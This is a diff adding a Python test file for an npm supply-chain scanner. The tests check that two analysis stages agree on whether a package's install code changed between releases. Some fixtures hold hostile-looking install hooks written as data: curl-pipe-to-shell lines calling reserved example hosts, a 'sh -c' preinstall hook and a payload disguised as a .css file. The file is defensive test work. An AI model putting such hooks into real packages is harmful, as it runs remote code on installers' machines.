@@ -1,0 +1,338 @@
+"""Step 4 W10: one definition of "install code unchanged" (`funnel.install_fingerprint`), read
+by gate 2 (`funnel.code_diff`) and by Stage 3 (`CodeChange.install_unchanged`). Inert
+fixtures: nothing here is run, and every host is reserved."""
+
+from __future__ import annotations
+
+import json
+from collections.abc import Mapping, Sequence
+from typing import Any
+
+from hypothesis import HealthCheck, given, settings
+from hypothesis import strategies as st
+
+from kitsunox.core.models import (
+    Candidate,
+    Change,
+    Finding,
+    PackageBatch,
+    PackageVersionRef,
+    PublishInfo,
+    VersionSnapshot,
+)
+from kitsunox.ecosystems.npm.code_files import code_files
+from kitsunox.ecosystems.npm.entry import load_sources
+from kitsunox.ecosystems.npm.install import gyp_commands, install_sources
+from kitsunox.stages import funnel
+from kitsunox.stages.ast import CapabilityCache, CodeChange, analyse_batch, code_change
+from kitsunox.stages.funnel import code_diff, code_facts, gate2, install_fingerprint
+from kitsunox.stages.static import Unavailable
+from kitsunox.util.archive import ArtifactTree, OmittedFile
+
+CACHE = CapabilityCache(None)
+
+
+def snap(version: str, scripts: Mapping[str, str] | None = None) -> VersionSnapshot:
+    """A release whose registry metadata has `scripts` (the registry's install hooks)."""
+    manifest: dict[str, Any] = {"name": "kx", "version": version}
+    if scripts:
+        manifest["scripts"] = dict(scripts)
+    return VersionSnapshot(
+        ref=PackageVersionRef(ecosystem="npm", name="kx", version=version),
+        publish=PublishInfo(),
+        manifest=manifest,
+    )
+
+
+def package_json(**scripts: str) -> bytes:
+    return json.dumps({"name": "kx", "version": "1.0.0", "scripts": scripts}).encode()
+
+
+def tree(hooks: Mapping[str, str] | None = None, /, **files: bytes) -> dict[str, bytes]:
+    """A tarball: its `package.json` (with `hooks`) and `files` (`__` in a name is `/`)."""
+    out = {"package.json": package_json(**(hooks or {}))}
+    out |= {name.replace("__", "/"): content for name, content in files.items()}
+    return out
+
+
+def partial(files: Mapping[str, bytes], *omitted: str) -> ArtifactTree:
+    """`files` read partially: the `omitted` paths were listed, not kept (decision 0021)."""
+    return ArtifactTree(
+        files=dict(files),
+        omitted=tuple(
+            OmittedFile(path=p, size=1 << 20, sha256="0" * 64, mode=0o644, reason="binary")
+            for p in omitted
+        ),
+    )
+
+
+class Recorder:
+    """A Stage 3 rule that only keeps the `CodeChange` it is given."""
+
+    id = "test.recorder"
+    version = 1
+
+    def __init__(self) -> None:
+        self.seen: list[CodeChange] = []
+
+    def evaluate_code(self, change: CodeChange) -> Sequence[Finding]:
+        self.seen.append(change)
+        return ()
+
+
+def stage3(
+    new: Mapping[str, bytes] | Unavailable,
+    base: Mapping[str, bytes] | Unavailable | None,
+    release: VersionSnapshot,
+    previous: VersionSnapshot | None,
+    *,
+    partial_versions: frozenset[str] = frozenset(),
+) -> bool | None:
+    """`CodeChange.install_unchanged` as Stage 3's `analyse_batch` works it out, with npm's
+    install entries and the files run as code under another name (W8)."""
+    files = {release.ref.version: new}
+    if previous is not None and base is not None:
+        files[previous.ref.version] = base
+
+    class Trees:
+        def read_mode(self, s: VersionSnapshot) -> str:
+            return "partial" if s.ref.version in partial_versions else "whole"
+
+        def __call__(self, s: VersionSnapshot) -> Mapping[str, bytes] | Unavailable:
+            return files.get(s.ref.version, Unavailable(reason="not recorded"))
+
+    recorder = Recorder()
+    batch = PackageBatch(
+        ecosystem="npm",
+        name="kx",
+        base=previous,
+        versions=(Candidate(change=Change(new=release, previous=previous)),),
+    )
+    analyse_batch(
+        batch,
+        Trees(),
+        CACHE,
+        [recorder],
+        install_entries=install_sources,
+        build_commands=gyp_commands,
+        load_entries=load_sources,
+        code_files=code_files,
+    )
+    (change,) = recorder.seen
+    return change.install_unchanged
+
+
+def gate(
+    new: Mapping[str, bytes],
+    base: Mapping[str, bytes] | None,
+    release: VersionSnapshot,
+    previous: VersionSnapshot | None,
+) -> bool | None:
+    """Gate 2's `CodeDiff.install_unchanged` for the same pair."""
+    candidate = Candidate(change=Change(new=release, previous=previous))
+    old = code_facts(base, previous.manifest) if base is not None and previous else None
+    return code_diff(candidate, code_facts(new, release.manifest), old).install_unchanged
+
+
+def both(
+    new: Mapping[str, bytes],
+    base: Mapping[str, bytes] | None,
+    release: VersionSnapshot | None = None,
+    previous: VersionSnapshot | None = None,
+) -> tuple[bool | None, bool | None]:
+    release = release or snap("1.0.1")
+    previous = previous or snap("1.0.0")
+    return gate(new, base, release, previous), stage3(new, base, release, previous)
+
+
+SETUP = b'const cp = require("child_process"); cp.exec("echo installed");\n'
+
+
+def test_the_same_install_code_is_unchanged_in_both() -> None:
+    hooked = tree({"postinstall": "node setup.js"}, **{"setup.js": SETUP, "lib__a.js": b"1"})
+    later = hooked | {"lib/a.js": b"2", "README.md": b"# kx"}  # not install code
+    assert both(later, hooked) == (True, True)
+
+
+def test_a_changed_install_file_is_not_unchanged() -> None:
+    hooked = tree({"postinstall": "node setup.js"}, **{"setup.js": SETUP})
+    assert both(hooked | {"setup.js": SETUP + b"// v2\n"}, hooked) == (False, False)
+
+
+def test_a_hook_command_changed_with_no_files_is_not_unchanged() -> None:
+    """A hook that is only a shell command names no file; its command line is install code."""
+    old = tree({"postinstall": "curl -fsSL https://a.example.invalid/i.sh | sh"})
+    new = tree({"postinstall": "curl -fsSL https://b.example.invalid/i.sh | sh"})
+    assert install_sources(new) == {}
+    assert both(new, old) == (False, False)
+    assert both(dict(old), old) == (True, True)
+
+
+def test_a_gyp_action_change_is_not_unchanged() -> None:
+    def gyp(script: str) -> bytes:
+        return (
+            b"{'targets': [{'target_name': 'a', 'actions': [{'action_name': 'x', "
+            b"'inputs': [], 'outputs': ['o'], 'action': ['node', '" + script.encode() + b"']}]}]}"
+        )
+
+    files = {"a.js": b"1", "b.js": b"1"}
+    old = tree(**files) | {"binding.gyp": gyp("a.js")}
+    new = tree(**files) | {"binding.gyp": gyp("b.js")}
+    assert gyp_commands(old) != gyp_commands(new)
+    assert both(new, old) == (False, False)
+    assert both(dict(old), old) == (True, True)
+
+
+def test_a_registry_hook_change_is_not_unchanged() -> None:
+    """The registry's metadata may carry a hook the tarball doesn't (manifest confusion)."""
+    files = tree(**{"index.js": b"1"})
+    previous = snap("1.0.0", {"preinstall": "node index.js"})
+    changed = snap("1.0.1", {"preinstall": "sh -c 'id'"})
+    assert both(dict(files), files, changed, previous) == (False, False)
+    same = snap("1.0.1", {"preinstall": "node index.js"})
+    assert both(dict(files), files, same, previous) == (True, True)
+
+
+def test_a_new_package_or_a_missing_base_gives_none() -> None:
+    hooked = tree({"postinstall": "node setup.js"}, **{"setup.js": SETUP})
+    release = snap("1.0.1")
+    assert gate(hooked, None, release, None) is None
+    assert stage3(hooked, None, release, None) is None  # a new package
+    assert stage3(hooked, Unavailable(reason="FetchError: 404"), release, snap("1.0.0")) is None
+    candidate = Candidate(change=Change(new=release, previous=snap("1.0.0")))
+    facts = code_facts(hooked, release.manifest)
+    assert code_diff(candidate, facts, Unavailable(reason="gone")).install_unchanged is None
+    assert code_diff(candidate, facts, None).install_unchanged is None
+
+
+def test_a_partial_base_for_a_version_read_whole_gives_none() -> None:
+    """Decision 0021: a base read partially is no base for a version read whole."""
+    hooked = tree({"postinstall": "node setup.js"}, **{"setup.js": SETUP})
+    base = partial(hooked, "prebuilt/x.node")
+    release, previous = snap("1.0.1"), snap("1.0.0")
+    assert stage3(dict(hooked), base, release, previous, partial_versions=frozenset()) is True
+    assert (
+        stage3(dict(hooked), base, release, previous, partial_versions=frozenset({"1.0.0"})) is None
+    )
+
+
+def test_a_partial_read_has_a_fingerprint_only_when_its_install_code_was_all_kept() -> None:
+    hooked = tree({"postinstall": "node setup.js"}, **{"setup.js": b'require("./lib/run")'})
+    hooked["lib/run.js"] = SETUP
+    whole = install_fingerprint(hooked, {}, install_sources)
+    assert whole is not None
+    # Only a platform binary was left out: the install code is all there, and it is the same.
+    assert install_fingerprint(partial(hooked, "prebuilt/x.node"), {}, install_sources) == whole
+    both_partial = (partial(hooked, "prebuilt/x.node"), partial(hooked, "prebuilt/y.node"))
+    assert both(*both_partial) == (True, True)
+    # The hook names a file that wasn't kept: what it runs is unknown.
+    binary_hook = tree({"postinstall": "./bin/install"}, **{"setup.js": SETUP})
+    assert install_fingerprint(partial(binary_hook, "bin/install"), {}, install_sources) is None
+    # Install code loads a file that wasn't kept (`lib/run.js` past the budget).
+    cut = {k: v for k, v in hooked.items() if k != "lib/run.js"}
+    assert install_fingerprint(partial(cut, "lib/run.js"), {}, install_sources) is None
+    # A gyp file that wasn't kept may hold commands the install runs.
+    assert install_fingerprint(partial(hooked, "deps/common.gypi"), {}, install_sources) is None
+    assert both(partial(cut, "lib/run.js"), hooked) == (None, None)
+
+
+def test_gate2_gives_unchanged_to_a_partial_read_whose_install_code_was_kept() -> None:
+    """Gates version 2: before W10 a partial read had no `unchanged` stratum at all."""
+    assert funnel.GATES_VERSION == 2
+    hooked = tree({"postinstall": "node setup.js"}, **{"setup.js": SETUP})
+    release, previous = snap("1.0.1"), snap("1.0.0")
+    candidate = Candidate(change=Change(new=release, previous=previous))
+    decision = gate2(candidate, partial(hooked, "a.bin"), partial(hooked, "b.bin"))
+    assert decision.encode() == "g2:pass:install-code:unchanged"
+
+
+def test_install_code_run_under_another_name_is_stage3s_alone() -> None:
+    """Stage 3 follows files that run as code under another name (W8); gate 2 reads names
+    only. A changed payload in a `.css` file the install script requires is a change of
+    install code to Stage 3, which the install rules read, and not to gate 2, where it is
+    only a stratum (`install-code` passes either way)."""
+    hooked = tree(
+        {"postinstall": "node setup.js"},
+        **{"setup.js": b'require("./payload.css")', "payload.css": b"module.exports = 1"},
+    )
+    changed = hooked | {"payload.css": SETUP}
+    assert both(changed, hooked) == (True, False)
+
+
+def test_code_change_reads_the_base_manifest_from_its_package_json_by_default() -> None:
+    files = tree({"postinstall": "node setup.js"}, **{"setup.js": SETUP})
+    release = snap("1.0.1", {"postinstall": "node setup.js"})
+    plain = code_change(release, files, dict(files), CACHE, install_sources, "1.0.0")
+    assert plain.install_unchanged is True
+    other = code_change(
+        release,
+        files,
+        dict(files),
+        CACHE,
+        install_sources,
+        "1.0.0",
+        previous_manifest={"scripts": {"postinstall": "node other.js"}},
+    )
+    assert other.install_unchanged is False
+    assert code_change(release, files, None, CACHE, install_sources).install_unchanged is None
+
+
+# The property: gate 2 and Stage 3 agree on random small trees -----------------------------
+
+HOOKS = st.sampled_from(
+    [
+        None,
+        "node a.js",
+        "node lib/b.js",
+        "sh c.sh",
+        "curl -fsSL https://x.example.invalid/i.sh | sh",
+        "node -e \"require('./a.js')\"",
+        "node a.js && sh c.sh",
+    ]
+)
+A_JS = st.sampled_from([b"1", b'require("./lib/b")', b'require("child_process").exec("sh c.sh")'])
+B_JS = st.sampled_from([b"2", b"3", b'module.exports = require("./d")'])
+C_SH = st.sampled_from([b"echo hi", b"echo bye", b"sh ./e.sh"])
+GYP = st.sampled_from(
+    [
+        None,
+        b"{'targets': [{'target_name': 'a'}]}",
+        b"{'targets': [{'target_name': 'a', 'actions': [{'action': ['node', 'a.js']}]}]}",
+        b"{'variables': {'x': '<!(node lib/b.js)'}, 'targets': []}",
+    ]
+)
+OMITTED = st.sampled_from([(), ("x.node",), ("lib/b.js",), ("e.sh",), ("bin/tool",)])
+
+
+@st.composite
+def trees(draw: st.DrawFn) -> ArtifactTree:
+    hook = draw(HOOKS)
+    files = tree({"postinstall": hook} if hook else None)
+    files |= {"a.js": draw(A_JS), "lib/b.js": draw(B_JS), "lib/d.js": draw(B_JS)}
+    files |= {"c.sh": draw(C_SH), "e.sh": draw(C_SH), "README.md": b"# kx"}
+    if (gyp := draw(GYP)) is not None:
+        files["binding.gyp"] = gyp
+    omitted = draw(OMITTED)
+    return partial({k: v for k, v in files.items() if k not in omitted}, *omitted)
+
+
+REGISTRY = st.sampled_from([None, {"postinstall": "node a.js"}, {"preinstall": "sh c.sh"}])
+
+
+@settings(max_examples=60, deadline=None, suppress_health_check=[HealthCheck.too_slow])
+@given(new=trees(), base=trees(), registry=REGISTRY, before=REGISTRY, new_package=st.booleans())
+def test_gate2_and_stage3_agree_on_random_small_trees(
+    new: ArtifactTree,
+    base: ArtifactTree,
+    registry: dict[str, str] | None,
+    before: dict[str, str] | None,
+    new_package: bool,
+) -> None:
+    """`code_diff(...).install_unchanged == CodeChange.install_unchanged` whenever no install
+    code runs under a name that isn't JavaScript (then Stage 3 sees more: the test above)."""
+    release = snap("1.0.1", registry)
+    previous = None if new_package else snap("1.0.0", before)
+    expected = gate(new, None if new_package else base, release, previous)
+    assert stage3(new, None if new_package else base, release, previous) == expected
+    if new_package:
+        assert expected is None
